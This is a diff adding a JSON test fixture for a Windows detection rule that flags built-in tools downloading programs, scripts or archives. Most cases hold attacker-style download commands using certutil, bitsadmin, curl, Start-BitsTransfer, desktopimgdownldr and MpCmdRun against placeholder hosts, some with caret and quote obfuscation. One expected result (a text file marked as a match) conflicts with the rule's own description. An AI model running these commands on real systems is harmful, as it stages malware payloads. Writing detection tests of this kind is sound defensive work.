@@ -1,0 +1,501 @@
+{
+  "rule": "rule.windows_tool_downloads_file",
+  "description": "certutil, bitsadmin, curl, desktopimgdownldr or PowerShell's BITS cmdlet bringing a program, a script or an archive from an address matches, in both path forms and with the tricks of the folding, and so do certutil under another name and the tools with no reason to fetch; revocation lists, certificates, pages and data do not, nor does the tool's own .exe.",
+  "cases": [
+    {
+      "name": "certutil brings a program -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -urlcache -split -f https://files.example/tool.exe C:\\ProgramData\\tool.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "device form: bitsadmin brings an archive -> match",
+      "event": {
+        "Image": "\\Device\\HarddiskVolume3\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin /transfer job1 /download /priority high http://203.0.113.20/pack.zip C:\\ProgramData\\pack.zip"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "tricks: blanks, carets, quotes and slashes -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe   /url^cache   \"/sp\"lit  -f   \"https://files.example/s^tage.dll\"   C:\\ProgramData\\stage.dll"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "curl.exe saves an installer whose name ends as install -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "C:\\Windows\\System32\\curl.exe -L --output C:\\Temp\\install.exe https://files.example/install.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "curl with joined switches and the remote name -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\curl.exe\" -fsSLO https://files.example/run.ps1"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "curl with a password hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl -u alice:<redacted> -o setup.msi https://files.example/setup.msi"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "bitsadmin with the address's password hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin /transfer job1 https://bob:<redacted>@files.example/pack.zip C:\\ProgramData\\pack.zip"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "certutil with the address's password hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -urlcache -f https://bob:<redacted>@files.example/tool.exe C:\\ProgramData\\tool.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\shell.exe https://files.example/shell.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\win.exe https://files.example/win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings bin.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\bin.exe https://files.example/bin.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings admin.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\admin.exe https://files.example/admin.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings util.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\util.exe https://files.example/util.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: curl.exe brings url.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\url.exe https://files.example/url.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: certutil.exe brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/shell.exe C:\\ProgramData\\shell.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: certutil.exe brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/win.exe C:\\ProgramData\\win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: certutil.exe brings admin.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/admin.exe C:\\ProgramData\\admin.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: certutil.exe brings util.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/util.exe C:\\ProgramData\\util.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: bitsadmin.exe brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer job1 https://files.example/shell.exe C:\\ProgramData\\shell.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: bitsadmin.exe brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer job1 https://files.example/win.exe C:\\ProgramData\\win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: bitsadmin.exe brings admin.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer job1 https://files.example/admin.exe C:\\ProgramData\\admin.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: bitsadmin.exe brings util.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer job1 https://files.example/util.exe C:\\ProgramData\\util.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: powershell.exe with the BITS cmdlet brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer https://files.example/shell.exe C:\\ProgramData\\shell.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: powershell.exe with the BITS cmdlet brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer https://files.example/win.exe C:\\ProgramData\\win.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: powershell.exe with the BITS cmdlet brings admin.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer https://files.example/admin.exe C:\\ProgramData\\admin.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: powershell.exe with the BITS cmdlet brings util.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer https://files.example/util.exe C:\\ProgramData\\util.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: pwsh.exe with the BITS cmdlet brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "pwsh.exe -c \"Start-BitsTransfer https://files.example/shell.exe C:\\ProgramData\\shell.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: pwsh.exe with the BITS cmdlet brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "pwsh.exe -c \"Start-BitsTransfer https://files.example/win.exe C:\\ProgramData\\win.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: desktopimgdownldr.exe brings shell.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\desktopimgdownldr.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "desktopimgdownldr.exe /lockscreenurl:https://files.example/shell.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: desktopimgdownldr.exe brings win.exe -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\desktopimgdownldr.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "desktopimgdownldr.exe /lockscreenurl:https://files.example/win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: certutil.exe brings win.exe under the name it has -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as certutil's own, with a path after the address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f https://files.example/myutil.exe C:\\ProgramData\\myutil.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a name that ends as a tool's own: bitsadmin.exe brings win.exe to another drive -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer job1 https://files.example/win.exe F:\\Work\\win.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "certutil brings a text -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -urlcache -f http://203.0.113.20/readme.txt C:\\ProgramData\\r.txt"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "certutil with -verifyctl -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -verifyctl -f -split https://files.example/a.7z"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "certutil under another name, whatever the file -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Tools\\cu.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "cu.exe -urlcache -f https://files.example/a C:\\ProgramData\\a"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "the BITS cmdlet brings a program -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer -Source https://files.example/tool.exe -Destination C:\\ProgramData\\tool.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "the lock screen's tool brings a program -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\desktopimgdownldr.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "desktopimgdownldr.exe /lockscreenurl:https://files.example/tool.exe /eventName:desktopimgdownldr"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "Defender's command-line tool is given an address -> match",
+      "event": {
+        "Image": "C:\\Program Files\\Windows Defender\\MpCmdRun.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "MpCmdRun.exe -DownloadFile -url https://files.example/a -path C:\\ProgramData\\a"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "expected false alarm: an installer brought by a script -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl -L -o C:\\Temp\\7z2409-x64.exe https://downloads.example.org/7zip/7z2409-x64.exe"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "near miss: certutil brings a revocation list -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -urlcache -split -f http://pki.example/issuing-ca.crl C:\\ProgramData\\issuing-ca.crl"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "the line is not known (CommandLine null) -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": null
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: certutil checks a certificate with its revocation list -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil.exe -verify -urlfetch D:\\Certs\\web01.cer"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: certutil's checksum of a program -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certutil -hashfile C:\\Users\\alice\\Downloads\\setup.exe SHA256"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: curl.exe saves data -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "C:\\Windows\\System32\\curl.exe -s -o D:\\Reports\\tickets.json https://intranet.example.com/api/tickets"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: curl reads the headers of an archive and saves nothing -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\curl.exe\" -I https://downloads.example.org/zlib.zip"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: bitsadmin.exe lists the jobs -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /list /allusers /verbose"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: powershell.exe brings data with BITS -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -c \"Start-BitsTransfer -Source https://data.example/prices.csv -Destination D:\\Data\\prices.csv\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: certutil.exe, named whole, brings a revocation list -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certutil.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "C:\\Windows\\System32\\certutil.exe -urlcache -f http://pki.example/issuing-ca.crl D:\\Certs\\issuing-ca.crl"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: curl.exe is given the address first -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe https://intranet.example.com/api/tickets -o D:\\Reports\\tickets.json"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: bitsadmin.exe, named whole, brings data -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin.exe /transfer prices /download https://data.example/prices.csv D:\\Data\\prices.csv"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: pwsh.exe brings data with BITS -> no match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -c \"Start-BitsTransfer https://data.example/prices.csv D:\\Data\\prices.csv\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "passes by, as the description says: curl.exe brings a program whose name ends as curl's -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -o C:\\ProgramData\\mycurl.exe https://files.example/mycurl.exe"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a picture for the lock screen -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\desktopimgdownldr.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "desktopimgdownldr.exe /lockscreenurl:https://intranet.example/lock.jpg /eventName:desktopimgdownldr"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "a cmd.exe that runs certutil is read when certutil starts -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "cmd.exe /c certutil -urlcache -f http://pki.example/issuing-ca.crl D:\\Certs\\issuing-ca.crl"
+      },
+      "expected_match": false
+    }
+  ]
+}
